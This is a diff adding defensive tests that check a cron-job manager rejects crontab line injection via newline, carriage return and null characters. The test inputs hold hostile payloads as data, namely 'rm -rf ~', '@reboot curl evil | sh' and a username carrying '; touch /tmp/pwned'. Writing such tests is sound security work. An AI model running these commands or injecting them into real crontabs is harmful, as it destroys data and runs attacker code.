@@ -86,6 +86,30 @@ describe("crontab line injection", () => {
     expect(shell.commands.some((cmd) => cmd.startsWith("crontab -u"))).toBe(false);
   });
 
+  it.each([
+    "echo a\n* * * * * rm -rf ~",
+    "echo a\r\n@reboot curl evil | sh",
+    "echo a\r* * * * * id",
+    "echo a\0b",
+    "   ",
+  ])("refuses commands that would not stay on one crontab line: %j", async (command) => {
+    shell.crontab = "# id: abcd-1234\n* * * * * echo hi\n";
+    await expect(addCronJob("* * * * *", command, "", "root")).rejects.toThrow(
+      "Invalid cron command"
+    );
+    await expect(addCronJob("* * * * *", command, "", "root", false, true)).rejects.toThrow(
+      "Invalid cron command"
+    );
+    await expect(
+      updateCronJob(
+        { id: "abcd-1234", schedule: "* * * * *", command: "echo hi", user: "root" },
+        "* * * * *",
+        command
+      )
+    ).rejects.toThrow("Invalid cron command");
+    expect(shell.commands.some((cmd) => cmd.startsWith("crontab -u"))).toBe(false);
+  });
+
   it("refuses usernames that are not plain usernames", async () => {
     await expect(
       addCronJob("* * * * *", "echo hi", "", "root; touch /tmp/pwned")
